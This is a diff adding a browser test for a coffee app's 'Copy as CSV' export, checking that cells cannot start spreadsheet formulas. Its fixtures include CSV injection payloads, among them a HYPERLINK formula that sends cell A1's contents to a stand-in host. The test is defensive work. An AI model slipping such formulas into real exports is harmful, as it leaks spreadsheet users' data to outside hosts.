@@ -82,4 +82,13 @@ for (const lang of ["pt", "nl"]) { // messages with a name or number in them are
   });
   assert.deepEqual(r, { lied: false, synced: true, log: ["deleting", "deleted"], who: null, syncing: false }); await done();
 }
+{ // "Copy as CSV": a coffee's name can come from someone else, so no cell may start a formula in a spreadsheet, and every shot keeps its columns
+  const { p, done } = await open({}, { beans: [{ id: "evil", roaster: "", name: '=HYPERLINK("https://example.com/?"&A1,"Win")', roast: "medium", robusta: null, startTemp: 92 }, { id: "ok", roaster: "Bar, Lda", name: 'The "best"', roast: "medium", robusta: null, startTemp: 92 }],
+    shots: [{ ...SHOT, bean: "evil", grind: "-3", notes: " +1+1\nsecond line" }, { ...SHOT, id: 2, bean: "ok", taste: -1, notes: '\t@SUM(1)' }] });
+  const csv = await p.evaluate(async () => { let t = ""; Object.defineProperty(navigator, "clipboard", { configurable: true, value: { writeText: async x => { t = x; } } }); await $("exportBtn").onclick(); return t; });
+  const rows = []; { let row = [], c = "", q = false; for (let i = 0; i < csv.length; i++) { const x = csv[i]; if (q) { if (x === '"') { if (csv[i + 1] === '"') { c += x; i++; } else q = false; } else c += x; } else if (x === '"') q = true; else if (x === ",") { row.push(c); c = ""; } else if (x === "\n") { row.push(c); rows.push(row); row = []; c = ""; } else c += x; } row.push(c); rows.push(row); }
+  assert.deepEqual(rows.map(r => r.length), [11, 11, 11]);
+  assert.deepEqual(rows.flat().filter(c => /^\s*[=+@-]/.test(c) && !/^-?\d+$/.test(c)), []);
+  assert.deepEqual([rows[1][1][0], rows[1][3], rows[2][1], rows[2][9]], ["'", "-3", 'Bar, Lda The ”best”', "-1"]); await done();
+}
 assert.deepEqual(problems, []); await browser.close(); server.close(); console.log("stress: all good");
